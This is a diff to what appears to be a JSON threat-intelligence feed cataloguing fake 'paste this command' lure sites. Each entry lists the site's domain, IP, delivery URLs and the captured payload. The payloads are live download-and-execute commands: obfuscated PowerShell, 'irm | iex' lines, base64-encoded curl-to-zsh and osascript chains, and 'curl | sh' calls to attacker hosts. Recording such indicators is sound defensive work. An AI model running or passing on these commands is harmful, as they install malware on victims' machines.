@@ -1,5 +1,477 @@
 [
   {
+    "UrlDomain": "ancilehosting.co.uk",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "104.21.48.103"
+    ],
+    "Related": [],
+    "Payload": "powershell \"$cvH={$lyb='Invoke-~Expression'-split'\\~'; if($true){&($lyb[0]+$lyb[1])  $(while($true){&('Invoke-'+'RestMethod') ([regex]::Match('9qjateieriot[.]com/h9ux','9qj(.*)9ux').Groups[1].Value);break})}else{}};. $cvH\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxshnx1p074u0omlxqrh7hb4",
+    "ScannedAt": "2026-12-18T04:29:09.271000+00:00"
+  },
+  {
+    "UrlDomain": "setupactivates.great-site.net",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/osjzbospy2vdspsy=6b5d53a939f7594a"
+    ],
+    "IP": [
+      "185.27.134.252"
+    ],
+    "Related": [
+      {
+        "Value": "https://prediyama.icu/ivsceuio_dytq0iu",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "echo 'Y3VybCAtc2ZMIGh0dHBzOi8vZW50aXRsZW1lbnRjaGVjay5wcm8vcWcxYmZsL24zWUVHSWo4YVB1USB8IG9zYXNjcmlwdCAtbCBKYXZhU2NyaXB0' | base64 -d | zsh",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxshmkob07420omljy3dowyy",
+    "ScannedAt": "2026-12-18T04:28:06.649000+00:00"
+  },
+  {
+    "UrlDomain": "cyfuristic.infinityfreeapp.com",
+    "DeliveryUrl": [
+      "script.google.com",
+      "browser.older-codes.beer",
+      "softify.lat",
+      "2fcyfuristic.infinityfreeapp.com",
+      "modalelement.classlist.remove",
+      "spinnerelement.style.display"
+    ],
+    "PayloadUrl": [
+      "https://softify.lat/u/8ecec3ba",
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/w/8ecec3ba"
+    ],
+    "IP": [
+      "185.27.134.252"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=331d2262-c94f-4b42-9542-302281df6e31&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fcyfuristic[.]infinityfreeapp[.]com%2F%3Fi%3D1&os=Linux%20x86_64&lastVisitAt=2026-12-18T04%3A26%3A42.006Z&lastShellAt=2026-12-18T04%3A26%3A42.006Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/u/8ecec3ba"
+    ],
+    "ReportId": "cmxshl179072r0oml5deqvilu",
+    "ScannedAt": "2026-12-18T04:26:54.725000+00:00"
+  },
+  {
+    "UrlDomain": "martaflowers.art",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/a8c31085153e8a02"
+    ],
+    "IP": [
+      "199.192.27.139"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29959465",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&_v=29959465",
+        "Type": "Reference"
+      },
+      {
+        "Value": "s",
+        "Type": "Hostname"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/a8c31085153e8a02'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/a8c31085153e8a02"
+    ],
+    "ReportId": "cmxshjgiu070k0omlvi4ngppo",
+    "ScannedAt": "2026-12-18T04:25:41.263000+00:00"
+  },
+  {
+    "UrlDomain": "bingo4dluna.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "66.29.132.105"
+    ],
+    "Related": [],
+    "Payload": "powershell \"$cvH={$lyb='Invoke-~Expression'-split'\\~'; if($true){&($lyb[0]+$lyb[1])  $(while($true){&('Invoke-'+'RestMethod') ([regex]::Match('9qjateieriot[.]com/h9ux','9qj(.*)9ux').Groups[1].Value);break})}else{}};. $cvH\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxshiy3x07010omlbhlfxol0",
+    "ScannedAt": "2026-12-18T04:25:17.362000+00:00"
+  },
+  {
+    "UrlDomain": "ec2-34-228-155-231.compute-1.amazonaws.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/740fc8c921a8ce7c"
+    ],
+    "IP": [
+      "34.228.155.231"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&_v=29959464",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&amp;_v=29959464",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/740fc8c921a8ce7c'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/740fc8c921a8ce7c"
+    ],
+    "ReportId": "cmxshi7ei06y50omle78krtz5",
+    "ScannedAt": "2026-12-18T04:24:42.817000+00:00"
+  },
+  {
+    "UrlDomain": "iamkorean.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "162.244.253.20"
+    ],
+    "Related": [],
+    "Payload": "_f390=e0fd4cac0f;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Jyb3dzZXIub2xkZXItY29kZXMuYmVlci9wLzU4ZmU4NzI2NzMxMWY1NzExOTNmNTg4ZGNhYTlhZGE4NDA0ZTI3MmFlZTcwNThhYTEwNWE0MmQ1Mzc3NjNiMGYnKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxsh5t1k06s10omlahx1aavm",
+    "ScannedAt": "2026-12-18T04:15:04.332000+00:00"
+  },
+  {
+    "UrlDomain": "aitoolfind.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "104.160.240.21"
+    ],
+    "Related": [],
+    "Payload": "_716b=c7802c9c0bbf;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Jyb3dzZXIub2xkZXItY29kZXMuYmVlci9wLzc5YTc4ZGQ2YThkYjY0YjJmMjQ2ZWMxMmExYTJiNjZlOWQ1MWQ1OWU2ZmY4M2I2Y2IxMDNkOTdiODJmMzJmYjAnKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxsh5r5e06rm0oml9b65s852",
+    "ScannedAt": "2026-12-18T04:15:01.853000+00:00"
+  },
+  {
+    "UrlDomain": "www.3urud.epizy.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer",
+      "script.google.com",
+      "softify.lat",
+      "2fwww.3urud.epizy"
+    ],
+    "PayloadUrl": [
+      "https://softify.lat/u/8ecec3ba",
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/w/8ecec3ba"
+    ],
+    "IP": [
+      "185.27.134.99"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29959451",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "curl -sL -d \"id=3ff808cb-1145-4bd2-b34f-4f52f6239efa&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]3urud[.]epizy[.]com%2F%3Fi%3D1&os=Linux%20x86_64&lastVisitAt=2026-12-18T04%3A13%3A14.816Z&lastShellAt=2026-12-18T04%3A13%3A14.816Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/u/8ecec3ba"
+    ],
+    "ReportId": "cmxsh3qo906ot0omlc75n3rzy",
+    "ScannedAt": "2026-12-18T04:13:27.921000+00:00"
+  },
+  {
+    "UrlDomain": "smartshopperreview.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/5147382135ece2c8"
+    ],
+    "IP": [
+      "63.250.43.11"
+    ],
+    "Related": [
+      {
+        "Value": "https://vivid-sail-badger-zoor.pro/t.js?site=4f031fc8a70a23ffc71cdfa0f84c3af6",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29959451",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=7461e8c0bb505b66188eb183e88b86881ea65d410314faf5",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/5147382135ece2c8'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/5147382135ece2c8"
+    ],
+    "ReportId": "cmxsh2ass06mk0omlqudk0l36",
+    "ScannedAt": "2026-12-18T04:12:20.681000+00:00"
+  },
+  {
+    "UrlDomain": "www.ami.edu.cv",
+    "DeliveryUrl": [
+      "browser.older-codes.beer",
+      "script.google.com",
+      "softify.lat",
+      "2fwww.ami.edu"
+    ],
+    "PayloadUrl": [
+      "https://softify.lat/u/8ecec3ba",
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/w/8ecec3ba"
+    ],
+    "IP": [
+      "66.33.212.197"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=7818de85-5c1c-4752-8c1e-70e29c9d946e&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww.ami.edu.cv%2F&os=Linux%20x86_64&lastVisitAt=2026-12-18T04%3A05%3A31.820Z&lastShellAt=2026-12-18T04%3A05%3A31.820Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/u/8ecec3ba"
+    ],
+    "ReportId": "cmxsgtsq306hy0omltov6eeaa",
+    "ScannedAt": "2026-12-18T04:05:43.988000+00:00"
+  },
+  {
+    "UrlDomain": "adanareklam.com.tr",
+    "DeliveryUrl": [
+      "fastly.jsdelivr.net"
+    ],
+    "PayloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa",
+      "https://fastly.jsdelivr.net/g"
+    ],
+    "IP": [
+      "185.50.70.111"
+    ],
+    "Related": [],
+    "Payload": "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
+    "ResolvedDownloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa"
+    ],
+    "ReportId": "cmxsgrqba06ff0omlm0yf9epj",
+    "ScannedAt": "2026-12-18T04:04:07.566000+00:00"
+  },
+  {
+    "UrlDomain": "alpspccare.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f"
+    ],
+    "IP": [
+      "103.92.235.48"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f"
+    ],
+    "ReportId": "cmxsgqoys06el0omlut0f1kl5",
+    "ScannedAt": "2026-12-18T04:03:19.220000+00:00"
+  },
+  {
+    "UrlDomain": "trophypursuit.net",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/4b796fe61a04a228"
+    ],
+    "IP": [
+      "194.1.147.11"
+    ],
+    "Related": [
+      {
+        "Value": "https://fjord-greoor-84hhp.buzz/t.js?site=8735de443686bbb793a2f8e62848cb15",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=b9bb78ea241a8255eb076ae3d4aa6dc13e3b84ccbf21041c&amp;_v=29959442",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/4b796fe61a04a228'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/4b796fe61a04a228"
+    ],
+    "ReportId": "cmxsgq3r406dx0omlb0b9rkif",
+    "ScannedAt": "2026-12-18T04:02:51.522000+00:00"
+  },
+  {
+    "UrlDomain": "africatool.co.za",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f"
+    ],
+    "IP": [
+      "196.22.142.15"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f"
+    ],
+    "ReportId": "cmxsgppfq06bq0omldbxr4kay",
+    "ScannedAt": "2026-12-18T04:02:33.161000+00:00"
+  },
+  {
+    "UrlDomain": "agbud-kurow.pl",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/juliacole7016/fb894c-76f0-409f-86a6-150b951ae8b1/-/raw/main/f6-b192-43e3e8293d31"
+    ],
+    "IP": [
+      "94.152.206.6"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/juliacole7016/fb894c-76f0-409f-86a6-150b951ae8b1/-/raw/main/f6-b192-43e3e8293d31 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/juliacole7016/fb894c-76f0-409f-86a6-150b951ae8b1/-/raw/main/f6-b192-43e3e8293d31"
+    ],
+    "ReportId": "cmxsgpf4d06620oml32z6mjsp",
+    "ScannedAt": "2026-12-18T04:02:19.762000+00:00"
+  },
+  {
+    "UrlDomain": "trungnguyendesign.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f"
+    ],
+    "IP": [
+      "103.173.67.83"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f"
+    ],
+    "ReportId": "cmxsgpez406610omlvxg13mvw",
+    "ScannedAt": "2026-12-18T04:02:19.557000+00:00"
+  },
+  {
+    "UrlDomain": "agroshop.my",
+    "DeliveryUrl": [
+      "fastly.jsdelivr.net"
+    ],
+    "PayloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa",
+      "https://fastly.jsdelivr.net/g"
+    ],
+    "IP": [
+      "103.6.198.233"
+    ],
+    "Related": [],
+    "Payload": "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
+    "ResolvedDownloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa"
+    ],
+    "ReportId": "cmxsgpd5p065p0omlvteswf6f",
+    "ScannedAt": "2026-12-18T04:02:17.120000+00:00"
+  },
+  {
+    "UrlDomain": "confirmnollywood.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f"
+    ],
+    "IP": [
+      "178.128.162.234"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f"
+    ],
+    "ReportId": "cmxsgouyr064i0omlrfmyoymr",
+    "ScannedAt": "2026-12-18T04:01:53.664000+00:00"
+  },
+  {
+    "UrlDomain": "nomad-streetfood.ch",
+    "DeliveryUrl": [
+      "fastly.jsdelivr.net"
+    ],
+    "PayloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa",
+      "https://fastly.jsdelivr.net/g"
+    ],
+    "IP": [
+      "213.199.45.205"
+    ],
+    "Related": [],
+    "Payload": "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
+    "ResolvedDownloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa"
+    ],
+    "ReportId": "cmxsgonhh063n0omlp6eeyjto",
+    "ScannedAt": "2026-12-18T04:01:43.918000+00:00"
+  },
+  {
+    "UrlDomain": "agenmah.quest",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f"
+    ],
+    "IP": [
+      "104.21.89.19"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f"
+    ],
+    "ReportId": "cmxsgnvoc06140omli56xivm1",
+    "ScannedAt": "2026-12-18T04:01:07.375000+00:00"
+  },
+  {
     "UrlDomain": "agenmuh.cyou",
     "DeliveryUrl": [],
     "PayloadUrl": [
